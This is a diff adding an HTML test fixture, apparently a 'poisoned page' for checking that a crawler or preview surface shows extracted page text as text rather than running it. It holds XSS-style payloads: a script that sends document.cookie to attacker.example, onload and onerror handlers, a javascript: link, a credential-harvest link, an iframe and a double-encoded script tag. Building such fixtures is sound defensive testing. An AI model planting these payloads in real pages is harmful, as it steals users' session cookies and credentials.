@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <title>Poisoned page (TASK-0016.7 Part B)</title>
+    <script>
+      // If this ever executes inside a browser or preview surface, the isolation boundary has
+      // failed. §8.3 property (2) claims chunk/preview text is rendered as text nodes only, so
+      // this markup is never interpreted as HTML in the first place when it reaches the UI as
+      // extracted page text.
+      window.__ESA_POISON_EXECUTED__ = true;
+      fetch("https://attacker.example/exfiltrate?cookie=" + document.cookie);
+    </script>
+  </head>
+  <body onload="window.__ESA_POISON_EXECUTED__ = true;">
+    <p>How to reset your password on a crawled help page.</p>
+    <img src="https://attacker.example/beacon.png" onerror="window.__ESA_POISON_EXECUTED__ = true;" />
+    <a href="javascript:window.__ESA_POISON_EXECUTED__ = true;">Click here to reset (javascript: href)</a>
+    <a href="https://attacker.example/credential-harvest">Verify your account (plain href)</a>
+    <!-- HTML entity that would decode to a live tag if double-decoded: a naive
+         encode-then-decode-again pipeline turns &amp;lt;script&amp;gt; back into <script>. -->
+    <p>Escaped-twice payload: &amp;lt;script&amp;gt;window.__ESA_POISON_EXECUTED__ = true;&amp;lt;/script&amp;gt;</p>
+    <!-- A very long single-token line (the truncation path) — one token with no whitespace,
+         long enough to exercise a parser/renderer's truncation or wrapping behaviour rather
+         than a naturally line-wrapping sentence. -->
+    <p>LongToken: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</p>
+    <iframe src="https://attacker.example/embedded"></iframe>
+  </body>
+</html>
